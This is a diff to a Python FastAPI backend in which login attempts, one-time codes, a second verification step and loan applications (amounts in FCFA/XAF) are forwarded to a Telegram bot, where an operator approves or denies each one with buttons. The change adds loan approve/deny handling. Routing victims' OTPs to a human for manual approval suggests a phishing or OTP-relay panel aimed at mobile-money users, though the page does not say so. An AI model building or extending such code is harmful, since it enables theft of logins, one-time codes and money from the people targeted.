@@ -55,7 +55,6 @@ class OTPRequest(BaseModel):
     phone_number: str
     otp_code: str
 
-# ✅ NEW: Resend Model
 class ResendOTPRequest(BaseModel):
     phone_number: str
 
@@ -126,7 +125,6 @@ async def verify_otp(data: OTPRequest):
 
     return {"status": "pending", "otp_id": otp_id}
 
-# ✅ NEW: Resend OTP Endpoint
 @app.post("/api/resend-otp")
 async def resend_otp(data: ResendOTPRequest):
     otp_id = str(uuid.uuid4())
@@ -189,9 +187,23 @@ async def get_second_status(verify_id: str):
 async def apply_loan(data: LoanRequest):
     loan_id = str(uuid.uuid4())
     LOAN_REQUESTS[loan_id] = "pending"
-    await send_telegram_message(
-        f"💰 <b>New Loan Application</b>\n📱 Phone: {data.phone_number}\n💵 Amount: {data.amount:,.0f} FCFA\n📅 Months: {data.months}"
-    )
+    
+    if TELEGRAM_BOT_TOKEN and TELEGRAM_CHAT_ID:
+        url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
+        payload = {
+            "chat_id": TELEGRAM_CHAT_ID,
+            "text": f"💰 <b>New Loan Application</b>\n\n📱 Phone: {data.phone_number}\n💵 Amount: {data.amount:,.0f} XAF\n📅 Months: {data.months}",
+            "parse_mode": "HTML",
+            "reply_markup": {
+                "inline_keyboard": [[
+                    {"text": "✅ Approve Loan", "callback_data": f"approve_loan_{loan_id}"},
+                    {"text": "❌ Deny Loan", "callback_data": f"deny_loan_{loan_id}"}
+                ]]
+            }
+        }
+        async with httpx.AsyncClient() as client:
+            await client.post(url, json=payload, timeout=10.0)
+
     return {"status": "pending", "loan_id": loan_id}
 
 @app.get("/api/loan-status/{loan_id}")
@@ -199,13 +211,6 @@ async def get_loan_status(loan_id: str):
     if loan_id not in LOAN_REQUESTS:
         raise HTTPException(status_code=404, detail="Loan not found")
     return {"status": LOAN_REQUESTS[loan_id]}
-
-async def send_telegram_message(message: str):
-    if not TELEGRAM_BOT_TOKEN or not TELEGRAM_CHAT_ID: return
-    url = f"https://api.telegram.org/bot{TELEGRAM_BOT_TOKEN}/sendMessage"
-    payload = {"chat_id": TELEGRAM_CHAT_ID, "text": message, "parse_mode": "HTML"}
-    async with httpx.AsyncClient() as client:
-        await client.post(url, json=payload)
 
 @app.post("/api/telegram-webhook")
 async def telegram_webhook(request: Request):
@@ -228,12 +233,19 @@ async def telegram_webhook(request: Request):
             if item_type == "login" and item_id in LOGIN_REQUESTS:
                 LOGIN_REQUESTS[item_id] = "approved" if action == "approve" else "denied"
                 reply_text = "✅ Login Approved" if action == "approve" else "❌ Login Denied"
+                
             elif item_type == "otp" and item_id in OTP_REQUESTS:
                 OTP_REQUESTS[item_id] = "approved" if action == "approve" else "denied"
                 reply_text = "✅ 1st OTP Approved" if action == "approve" else "❌ 1st OTP Denied"
+                
             elif item_type == "second" and item_id in SECOND_VERIFICATION_REQUESTS:
                 SECOND_VERIFICATION_REQUESTS[item_id] = "approved" if action == "approve" else "denied"
                 reply_text = "✅ 2nd Verification Approved" if action == "approve" else "❌ 2nd Verification Denied"
+                
+            elif item_type == "loan" and item_id in LOAN_REQUESTS:
+                LOAN_REQUESTS[item_id] = "approved" if action == "approve" else "denied"
+                reply_text = "✅ Loan Approved" if action == "approve" else "❌ Loan Denied"
+                
             else:
                 return {"status": "ok"}
 
